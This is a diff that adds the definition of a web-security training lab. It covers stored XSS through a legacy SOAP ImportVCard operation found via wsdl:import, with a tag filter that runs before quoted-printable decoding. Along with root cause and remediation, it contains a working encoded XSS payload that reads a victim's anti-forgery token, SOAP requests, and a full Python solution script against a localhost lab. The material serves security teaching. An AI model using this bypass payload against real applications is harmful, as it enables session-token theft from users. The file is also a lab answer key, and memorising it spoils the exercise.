@@ -1,0 +1,321 @@
+id: soap-ins-vcard-import
+order: 69
+title: A vCard import found in an imported WSDL
+category: soap-api
+technique: stored
+api: soap
+api_entry:
+  type: SOAP API
+  endpoint: /soap/ContactExchange
+  docs: /soap/ContactExchange?wsdl
+difficulty: insane
+summary: Partner contacts come from the CRM over SOAP and can be shared with a colleague. The service has more than its page lists.
+description: |
+  **Contacts** are partner contacts from the CRM, synced through the **ContactExchange** SOAP service. The service
+  page lists two operations, and both refuse markup. A contact's owner can share the card with a colleague, who is
+  notified.
+
+  This is a chain: find every operation the service still has, find the one that checks a value before it is
+  decoded, and get the card in front of Priya.
+
+  **Objective:** read **Priya Shah**'s anti-forgery token (the `csrf-token` of that signed-in session). Script that shows it
+  in a dialog while Priya opens a contact card you shared solves the lab; the solution script prints it.
+application:
+  feature: Contacts (partner contact cards)
+  route: /contacts/[id]
+  method: GET ?wsdl → GET ?wsdl=legacy → SOAP ImportVCard → POST /contacts/:id/share (page) → GET /contacts/:id
+vulnerable_input:
+  source: SOAP ImportVCard (described only in the legacy WSDL the current WSDL imports)
+  name: 'VCard: FN with ENCODING=QUOTED-PRINTABLE'
+output_context: HTML element content (server-rendered page heading)
+sink: contacts/show.ejs — <h1 id="contact-name"><%- contact.nameHtml %></h1> from contactNameHtml() in src/routes/contacts.js
+cwe:
+  primary: CWE-79
+  related:
+  - id: CWE-180
+    name: 'Incorrect Behavior Order: Validate Before Canonicalize'
+  - id: CWE-1059
+    name: Insufficient Technical Documentation
+learning_objectives:
+- Follow wsdl:import to operations a service page does not list.
+- Beat a check that runs before quoted-printable decoding.
+- Chain a SOAP step with a page-only action that delivers the result to a victim.
+prerequisites:
+- Completed "CDATA past the directory sync's markup check".
+- Completed a Very Hard SOAP API lab.
+accounts:
+  attacker: alex.rivera
+  victim: priya.shah
+completion:
+  condition: A dialog opens while Priya views a shared contact card at /contacts/<id> (the solution shows the victim's anti-forgery token in it).
+  marker: dialog
+  delivery: stored
+  victim: priya.shah
+  route_pattern: ^/contacts/\d+$
+  victim_steps:
+  - login: victim
+  - goto: /notifications
+  - clickAndWait: a.feed-item[href^="/contacts/"]
+  - wait: 1500
+reset:
+  procedure: Select "Reset lab" (or run ./nexaconnect reset soap-ins-vcard-import). The database is recreated from the seed data.
+  control_api: 'POST /control/activate {"labId": "soap-ins-vcard-import", "profile": "vulnerable"}'
+implementation:
+  files:
+  - services/app/src/soap/contacts.js
+  - services/app/src/routes/contacts.js
+  region: lab:soap-ins-vcard-import
+  vulnerable: ImportVCard refuses < and > in the vCard text, then reads the card and decodes quoted-printable values; the decoded name is stored. The contact page prints the name as stored.
+  secure: The card is read and decoded first and the decoded values are checked; the contact page HTML-encodes the name.
+  secure_reference: services/app/src/soap/contacts.js and services/app/src/routes/contacts.js (#region lab:soap-ins-vcard-import, secure branches)
+  data_flow:
+  - 'Way in: /soap/ContactExchange?wsdl has <wsdl:import location="…?wsdl=legacy">; the legacy WSDL describes ImportVCard'
+  - 'Source: ImportVCard <VCard> with FN;ENCODING=QUOTED-PRINTABLE:Lena Hoff=3Cimg src=3Dx onerror=3D…=3E'
+  - 'Filter: /[<>]/ on the vCard text — =3C and =3E are not < and >'
+  - 'Decoding: parseVCard() decodes quoted-printable → the name holds <img …>'
+  - 'Storage: contacts.full_name → ContactId'
+  - 'Delivery: page form POST /contacts/:id/share {handle: priya.shah} → notification linking /contacts/:id'
+  - 'Sink: Priya opens the card; the heading prints the name raw'
+  root_cause: |
+    The check ran on the encoded form of the data and the decoder ran afterwards, in a legacy operation that kept the
+    old order. The page trusted the service's check instead of encoding at output.
+  remediation: |
+    Decode first, validate the decoded values, and encode at output. Retire legacy operations or give them the same
+    checks as the current ones; an imported WSDL is part of the attack surface.
+hints:
+- Read the WSDL to the end. Does it bring in anything else?
+- vCard values can be encoded. Which check sees the encoded form and which code sees the decoded one?
+- Only the owner can share a card, and only on its page. Priya is notified and opens it from the notifications.
+solution:
+  payload: FN;ENCODING=QUOTED-PRINTABLE:Lena Hoff=3Cimg src=3Dx onerror=3Dalert(document.querySelector('meta[name=3Dcsrf-token]').content)=3E
+  walkthrough: |
+    1. **Way in.** The service page (`/soap/ContactExchange`) lists `AddContact` and `ListContacts`. The WSDL starts
+       with `<wsdl:import namespace="urn:halcyon-logistics:contact-exchange:v2" location="http://localhost:8280/soap/ContactExchange?wsdl=legacy"/>`;
+       the legacy WSDL describes `ImportVCard` ("Old CRM connector … The vCard must be plain text.
+       ENCODING=QUOTED-PRINTABLE values are decoded").
+    2. **Key SOAP step.** `AddContact` with markup and `ImportVCard` with a literal `<` are refused (`VCard must be
+       plain text.`). The check reads the vCard as sent; quoted-printable values are decoded afterwards. Encode `<`,
+       `>` and `=` as `=3C`, `=3E`, `=3D`:
+       ```
+       curl -s http://localhost:8280/soap/ContactExchange -H 'Content-Type: text/xml; charset=utf-8' -H 'SOAPAction: "urn:halcyon-logistics:contact-exchange:v2/ImportVCard"' --data-binary @import.xml
+       ```
+       ```xml
+       <?xml version="1.0" encoding="utf-8"?>
+       <soap:Envelope xmlns:soap="http://schemas.xmlsoap.org/soap/envelope/">
+         <soap:Header><wsse:Security xmlns:wsse="http://docs.oasis-open.org/wss/2004/01/oasis-200401-wss-wssecurity-secext-1.0.xsd"><wsse:UsernameToken><wsse:Username>alex.rivera</wsse:Username><wsse:Password Type="http://docs.oasis-open.org/wss/2004/01/oasis-200401-wss-username-token-profile-1.0#PasswordText">nexa-lab-2026</wsse:Password></wsse:UsernameToken></wsse:Security></soap:Header>
+         <soap:Body>
+       <ImportVCard xmlns="urn:halcyon-logistics:contact-exchange:v2"><VCard>BEGIN:VCARD
+       VERSION:2.1
+       FN;ENCODING=QUOTED-PRINTABLE:Lena Hoff=3Cimg src=3Dx onerror=3Dalert(document.querySelector('meta[name=3Dcsrf-token]').content)=3E
+       ORG:Brightline Freight
+       END:VCARD</VCard></ImportVCard>
+         </soap:Body>
+       </soap:Envelope>
+       ```
+       → `200` with the `ContactId` (for example `3`).
+    3. **Page step.** Open `/contacts/3`: the heading shows your image (the dialog opens with your own token).
+       Sharing has no API; use the owner-only **Share** form with `priya.shah` (`POST /contacts/3/share`).
+    4. **Victim.** Run the victim simulation: Priya opens the notification and the dialog shows her anti-forgery token.
+
+    **Solution script** (Python 3.9+, standard library only). It launches the lab from the academy, runs every step above as
+    `alex.rivera`, then asks the academy to run the victim and prints what the script in the victim's browser showed:
+
+    ```python
+    #!/usr/bin/env python3
+    """A vCard import found in an imported WSDL: solution script.
+
+    Chain: ContactExchange's WSDL imports a legacy WSDL with ImportVCard -> import a vCard whose name is
+    quoted-printable (the plain-text check runs before decoding) -> share the contact on its page -> Priya opens it
+    from the notifications; the script in the victim's browser shows the victim's anti-forgery token."""
+    LAB = 'soap-ins-vcard-import'
+    import argparse, http.cookiejar, json, re, sys, urllib.error, urllib.parse, urllib.request
+
+    ARGS = argparse.ArgumentParser(description=__doc__)
+    ARGS.add_argument('--app', default='http://localhost:8280', help='NexaConnect address')
+    ARGS.add_argument('--academy', default='http://localhost:8290', help='XSS Academy address: launches the lab and runs the victim')
+    ARGS = ARGS.parse_args()
+    PASSWORD = 'nexa-lab-2026'
+
+
+    class Session:
+        """One signed-in browser: cookies, the page's anti-forgery token, JSON and raw requests."""
+
+        def __init__(self, base):
+            self.base, self.csrf = base.rstrip('/'), ''
+            self.opener = urllib.request.build_opener(urllib.request.HTTPCookieProcessor(http.cookiejar.CookieJar()))
+
+        def send(self, method, path, body=None, headers=None):
+            data = body.encode() if isinstance(body, str) else body
+            req = urllib.request.Request(self.base + path, data=data, method=method, headers={'X-CSRF-Token': self.csrf, **(headers or {})})
+            try:
+                with self.opener.open(req, timeout=30) as r:
+                    return r.status, r.headers, r.read().decode('utf-8', 'replace'), r.geturl()
+            except urllib.error.HTTPError as e:
+                return e.code, e.headers, e.read().decode('utf-8', 'replace'), e.geturl()
+
+        def json(self, method, path, obj=None, raw=None, headers=None):
+            body = raw if raw is not None else json.dumps(obj)
+            status, h, text, _ = self.send(method, path, body, {'Content-Type': 'application/json', **(headers or {})})
+            return status, h, (json.loads(text) if text[:1] in '{[' else text)
+
+        def get_json(self, path):
+            status, h, text, _ = self.send('GET', path, None, {'Accept': 'application/json'})
+            return status, h, (json.loads(text) if text[:1] in '{[' else text)
+
+        def page(self, path):
+            _, _, text, url = self.send('GET', path)
+            m = re.search(r'<meta name="csrf-token" content="([^"]*)"', text)
+            if m:
+                self.csrf = m.group(1)
+            return text, url
+
+        def form(self, path, fields):
+            _, _, text, url = self.send('POST', path, urllib.parse.urlencode({'_csrf': self.csrf, **fields}),
+                                        {'Content-Type': 'application/x-www-form-urlencoded'})
+            return text, url
+
+
+    def sign_in(handle):
+        s = Session(ARGS.app)
+        s.form('/login', {'email': handle, 'password': PASSWORD})
+        s.page('/dashboard')
+        if not s.csrf:
+            sys.exit(f'Could not sign in as {handle} at {ARGS.app}.')
+        return s
+
+
+    def academy(action, body):
+        base = ARGS.academy.rstrip('/')
+        req = urllib.request.Request(f'{base}/api/labs/{LAB}/{action}', data=json.dumps(body).encode(), method='POST',
+                                     headers={'Content-Type': 'application/json', 'Origin': base})
+        with urllib.request.urlopen(req, timeout=150) as r:
+            return json.load(r)
+
+
+    def launch():
+        academy('launch', {'profile': 'vulnerable'})
+        print(f'Launched {LAB} (vulnerable build, fresh data).')
+
+
+    def run_victim(delivered=''):
+        out = academy('verify', {'deliveredUrl': delivered})
+        hits = [e for e in out['result']['executions'] if e.get('originMatches') and e.get('routeMatches')]
+        for e in hits:
+            print(f"Victim's browser: {e['type']}({e['message']!r}) on {e['url']}")
+        print('Solved.' if hits else "No script ran in the victim's browser.")
+        return hits
+
+
+    def step(text):
+        print(f'-> {text}')
+
+
+    import html
+
+    WSSE = 'http://docs.oasis-open.org/wss/2004/01/oasis-200401-wss-wssecurity-secext-1.0.xsd'
+    PASSWORD_TEXT = 'http://docs.oasis-open.org/wss/2004/01/oasis-200401-wss-username-token-profile-1.0#PasswordText'
+    ENV = {'1.1': 'http://schemas.xmlsoap.org/soap/envelope/', '1.2': 'http://www.w3.org/2003/05/soap-envelope'}
+
+
+    def envelope(body, version='1.1', user='alex.rivera', encoding='utf-8', body_attrs=''):
+        """A SOAP envelope signed in with a WS-Security UsernameToken (account name and password)."""
+        return (f'<?xml version="1.0" encoding="{encoding}"?>\n'
+                f'<soap:Envelope xmlns:soap="{ENV[version]}">\n'
+                f'  <soap:Header><wsse:Security xmlns:wsse="{WSSE}"><wsse:UsernameToken><wsse:Username>{user}</wsse:Username>'
+                f'<wsse:Password Type="{PASSWORD_TEXT}">{PASSWORD}</wsse:Password></wsse:UsernameToken></wsse:Security></soap:Header>\n'
+                f'  <soap:Body{body_attrs}>\n{body}\n  </soap:Body>\n</soap:Envelope>\n')
+
+
+    def soap_headers(action, version='1.1', charset='utf-8'):
+        if version == '1.1':
+            return {'Content-Type': f'text/xml; charset={charset}', 'SOAPAction': f'"{action}"'}
+        return {'Content-Type': f'application/soap+xml; charset={charset}; action="{action}"'}
+
+
+    def soap(session, path, action, body, version='1.1', **kw):
+        """POST one SOAP request; returns (HTTP status, answer text)."""
+        status, _, text, _ = session.send('POST', path, envelope(body, version, **kw), soap_headers(action, version))
+        return status, text
+
+
+    def field(text, name):
+        """The text of the first <name> element in a SOAP answer (or the fault string)."""
+        m = re.search(rf'<(?:[\w.-]+:)?{name}\b[^>]*>([^<]*)</', text)
+        return html.unescape(m.group(1)) if m else None
+
+
+    def fault(text):
+        return field(text, 'faultstring') or field(text, 'Text') or text[:200]
+
+    NS = 'urn:halcyon-logistics:contact-exchange:v2'
+    TOKEN_ALERT = "alert(document.querySelector('meta[name=csrf-token]').content)"
+    NAME = f'Lena Hoff<img src=x onerror={TOKEN_ALERT}>'
+
+    launch()
+    alex = sign_in('alex.rivera')
+
+    step('1. The service page lists AddContact and ListContacts; the WSDL imports a legacy WSDL.')
+    _, _, wsdl, _ = alex.send('GET', '/soap/ContactExchange?wsdl')
+    location = re.search(r'<wsdl:import [^>]*location="([^"]+)"', wsdl).group(1)
+    _, _, legacy, _ = alex.send('GET', urllib.parse.urlparse(location).path + '?' + urllib.parse.urlparse(location).query)
+    print('  ', location, '->', sorted(set(re.findall(r'operation name="(\w+)"', legacy))))
+
+    step('2. ImportVCard refuses < and > in the vCard; quoted-printable values are decoded after that check.')
+    card = 'BEGIN:VCARD\nVERSION:2.1\nFN:' + NAME + '\nEND:VCARD'
+    status, text = soap(alex, '/soap/ContactExchange', f'{NS}/ImportVCard', f'<ImportVCard xmlns="{NS}"><VCard>{card.replace("<", "&lt;").replace(">", "&gt;")}</VCard></ImportVCard>')
+    print('   literal:', status, fault(text))
+    qp = ''.join(f'={ord(c):02X}' if c in '<>=' else c for c in NAME)
+    card = f'BEGIN:VCARD\nVERSION:2.1\nFN;ENCODING=QUOTED-PRINTABLE:{qp}\nORG:Brightline Freight\nEND:VCARD'
+    status, text = soap(alex, '/soap/ContactExchange', f'{NS}/ImportVCard', f'<ImportVCard xmlns="{NS}"><VCard>{card}</VCard></ImportVCard>')
+    contact = field(text, 'ContactId')
+    print('   quoted-printable:', status, 'contact', contact)
+
+    step('3. Share the card with Priya on its page (owner-only form; no API).')
+    alex.page(f'/contacts/{contact}')
+    _, url = alex.form(f'/contacts/{contact}/share', {'handle': 'priya.shah'})
+    print('  ', url)
+
+    step('4. Priya opens the shared card from the notifications.')
+    hits = run_victim()
+    if hits:
+        print(f"Priya's anti-forgery token: {hits[0]['message']}")
+    sys.exit(0 if hits else 1)
+    ```
+
+    Run it with `python3 solve.py --app http://localhost:8280 --academy http://localhost:8290`.
+regression:
+  attacker_steps:
+  - login: attacker
+  - goto: /developers/console
+  - select:
+      selector: '#console-method'
+      value: POST
+  - fill:
+      selector: '#console-url'
+      value: /soap/ContactExchange
+  - fill:
+      selector: '#console-headers'
+      value: |-
+        Content-Type: text/xml; charset=utf-8
+        SOAPAction: "urn:halcyon-logistics:contact-exchange:v2/ImportVCard"
+  - fill:
+      selector: '#console-body'
+      value: |-
+        <?xml version="1.0" encoding="utf-8"?>
+        <soap:Envelope xmlns:soap="http://schemas.xmlsoap.org/soap/envelope/">
+          <soap:Header><wsse:Security xmlns:wsse="http://docs.oasis-open.org/wss/2004/01/oasis-200401-wss-wssecurity-secext-1.0.xsd"><wsse:UsernameToken><wsse:Username>alex.rivera</wsse:Username><wsse:Password Type="http://docs.oasis-open.org/wss/2004/01/oasis-200401-wss-username-token-profile-1.0#PasswordText">nexa-lab-2026</wsse:Password></wsse:UsernameToken></wsse:Security></soap:Header>
+          <soap:Body>
+        <ImportVCard xmlns="urn:halcyon-logistics:contact-exchange:v2"><VCard>BEGIN:VCARD
+        VERSION:2.1
+        FN;ENCODING=QUOTED-PRINTABLE:Lena Hoff=3Cimg src=3Dx onerror=3Dalert(document.querySelector('meta[name=3Dcsrf-token]').content)=3E
+        ORG:Brightline Freight
+        END:VCARD</VCard></ImportVCard>
+          </soap:Body>
+        </soap:Envelope>
+  - click: '#console-send'
+  - waitFor: '#console-response[data-done="1"]'
+  - goto: /contacts/3
+  - post:
+      path: /contacts/3/share
+      form:
+        handle: priya.shah
